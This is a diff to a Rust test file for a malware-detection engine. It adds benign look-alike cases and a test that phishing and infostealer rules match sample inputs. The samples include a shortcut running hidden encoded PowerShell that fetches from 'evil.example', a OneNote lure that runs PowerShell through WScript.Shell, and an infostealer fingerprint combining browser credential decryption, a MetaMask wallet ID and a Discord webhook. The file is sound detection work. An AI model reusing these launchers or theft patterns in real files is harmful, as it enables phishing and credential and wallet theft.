@@ -339,6 +339,29 @@ fn core_rules_stay_silent_on_benign_look_alikes() {
             "legitimate USB software disc autorun.inf launching Setup.exe",
             b"[autorun]\r\nopen=Setup.exe\r\nicon=Setup.exe,0\r\nlabel=MyDriverDisc\r\n".to_vec(),
         ),
+        (
+            "legitimate Windows .lnk shortcut to notepad.exe",
+            [
+                &[0x4C, 0x00, 0x00, 0x00, 0x01, 0x14, 0x02, 0x00][..],
+                b"C:\\Windows\\System32\\notepad.exe\0readme.txt",
+            ]
+            .concat(),
+        ),
+        (
+            "legitimate OneNote notebook with meeting notes (no embedded script)",
+            [
+                &[
+                    0xE4, 0x52, 0x5C, 0x7B, 0x8C, 0xD8, 0xA7, 0x4D, 0xAE, 0xB1, 0x53, 0x78, 0xD0,
+                    0x29, 0x96, 0xD3,
+                ][..],
+                b"Quarterly planning notes and architecture review checklist.",
+            ]
+            .concat(),
+        ),
+        (
+            "benign DPAPI credential backup utility (no crypto wallet, no C2 webhook)",
+            b"CryptUnprotectData\0Local State\0Login Data\0export_encrypted_vault.json".to_vec(),
+        ),
         ("0-byte empty file", Vec::new()),
     ];
 
@@ -366,5 +389,44 @@ fn core_usb_rules_detect_malicious_autorun_and_shortcut_worm() {
     assert!(
         hits.iter().any(|r| r == "S8C_USB_Shortcut_Worm_Script"),
         "expected S8C_USB_Shortcut_Worm_Script hit, got {hits:?}"
+    );
+}
+
+#[test]
+fn core_phishing_and_infostealer_rules_detect_positive_samples() {
+    let files = load_core_rule_files();
+    let engine = engine_builtin_plus_core(&files);
+
+    // 1. Malicious .lnk phishing launcher
+    let mut lnk = vec![0x4C, 0x00, 0x00, 0x00, 0x01, 0x14, 0x02, 0x00];
+    lnk.extend_from_slice(&utf16le(
+        r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -enc SQBFAFgA https://evil.example/a.ps1",
+    ));
+    let hits = matched_rules(&engine, &lnk);
+    assert!(
+        hits.iter().any(|r| r == "S8C_Phishing_LNK_Script_Launcher"),
+        "expected S8C_Phishing_LNK_Script_Launcher hit, got {hits:?}"
+    );
+
+    // 2. Malicious OneNote embedded script lure
+    let mut one = vec![
+        0xE4, 0x52, 0x5C, 0x7B, 0x8C, 0xD8, 0xA7, 0x4D, 0xAE, 0xB1, 0x53, 0x78, 0xD0, 0x29, 0x96,
+        0xD3,
+    ];
+    one.extend_from_slice(b"invoice.hta\0CreateObject(\"WScript.Shell\").Run \"powershell -nop\"");
+    let hits = matched_rules(&engine, &one);
+    assert!(
+        hits.iter()
+            .any(|r| r == "S8C_Phishing_OneNote_Embedded_Script"),
+        "expected S8C_Phishing_OneNote_Embedded_Script hit, got {hits:?}"
+    );
+
+    // 3. Infostealer combining DPAPI + browser + MetaMask extension ID + Discord webhook C2
+    let stealer = b"CryptUnprotectData\0Local State\0nkbihfbeogaeaoehlefnkodbefgpgknn\0https://discord.com/api/webhooks/123456/token";
+    let hits = matched_rules(&engine, stealer);
+    assert!(
+        hits.iter()
+            .any(|r| r == "S8C_Infostealer_Credential_Wallet_C2"),
+        "expected S8C_Infostealer_Credential_Wallet_C2 hit, got {hits:?}"
     );
 }
